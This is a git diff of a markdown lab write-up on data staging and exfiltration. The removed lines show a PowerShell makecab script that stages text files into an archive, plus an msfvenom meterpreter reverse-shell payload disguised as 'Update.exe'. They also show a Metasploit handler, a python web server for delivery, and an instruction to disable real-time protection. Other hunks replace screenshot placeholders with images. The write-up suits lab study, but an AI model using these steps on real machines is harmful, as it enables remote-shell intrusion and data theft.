@@ -72,71 +72,6 @@ for 7zip run
 
 <img width="407" height="155" alt="image" src="https://github.com/user-attachments/assets/8e9abcc1-21dd-48c5-8545-450c92daaa73" />
 
-i setup a .ps1 file with the following run command for makecab which can be seen bellow
-
-
-`$ddf = @(`
-    `'.OPTION EXPLICIT'`
-    `'.Set CabinetNameTemplate=enumeration-makecab.cab'`
-    `'.Set DiskDirectoryTemplate=C:\archives'`
-    `'.Set CompressionType=MSZIP'`
-    `'.Set Cabinet=on'`
-    `'.Set Compress=on'`
-`)`
-
-`$ddf += Get-ChildItem C:\temp\*.txt | ForEach-Object { $_.FullName }`
-
-`$ddf | Set-Content C:\archives\makecab.ddf`
-
-`makecab /F C:\archives\makecab.ddf`
-
-
-then verified using: ` Get-Item C:\archives\enumeration-makecab.cab `
-
-<img width="368" height="161" alt="image" src="https://github.com/user-attachments/assets/8aa8409c-a2fb-4324-b21c-33fd5bf85072" />
-
-
-once youve finished the enumeration you can check your archives using: ` Get-ChildItem C:\archives `
-
-it should look something like this
-
-<img width="404" height="138" alt="image" src="https://github.com/user-attachments/assets/9dc7daf3-a554-4b03-b72c-4af3e86627d7" />
-
-## Task 2
-
-1. create a payload on your kali vm
-`msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<Your_Kali_IP> LPORT=4444 -f exe > Update.exe `
-
-2. open `msfconsole`
-
-3. start the handler 
-
-` msf6 > use exploit/multi/handler `
-
-match the payload
-
-` msf6 exploit(multi/handler) > set payload windows/x64/meterpreter/reverse_tcp `
-
-then bind it to your kali
-
-`msf6 exploit(multi/handler) > set LHOST <Your_Kali_IP>
-msf6 exploit(multi/handler) > set LPORT 5555
-`
-
-and run it
-
-then start a python webserver on your kali in order to download the payload and access it on your windows vm
-
-`python3 -m http.server 80
-`
-
-<img width="576" height="442" alt="image" src="https://github.com/user-attachments/assets/e107ccd4-88f3-4de2-8366-da7669955a5c" />
-
-after disabling real time security you can run your payload and connect
-
-<img width="419" height="70" alt="image" src="https://github.com/user-attachments/assets/c98c1d12-5ee8-4ceb-a371-e96656e1b79b" />
-
-
 # Data Staging and Exfiltration
 
 ## Prerequisites
@@ -284,7 +219,7 @@ Get-Item C:\archives\enumeration-makecab.cab
 ```
 
 **Screenshot:**  
-[INSERT MAKECAB SCREENSHOT HERE]
+<img width="368" height="161" alt="image" src="https://github.com/user-attachments/assets/8aa8409c-a2fb-4324-b21c-33fd5bf85072" />
 
 ---
 
@@ -297,7 +232,7 @@ Get-ChildItem C:\archives
 ```
 
 **Screenshot:**  
-[INSERT FINAL ARCHIVE DIRECTORY SCREENSHOT HERE]
+<img width="404" height="138" alt="image" src="https://github.com/user-attachments/assets/9dc7daf3-a554-4b03-b72c-4af3e86627d7" />
 
 ---
 
@@ -342,7 +277,7 @@ python3 -m http.server 80
 ```
 
 **Screenshot:**  
-[INSERT PYTHON WEB SERVER SCREENSHOT HERE]
+img width="576" height="442" alt="image" src="https://github.com/user-attachments/assets/e107ccd4-88f3-4de2-8366-da7669955a5c" />
 
 ---
 
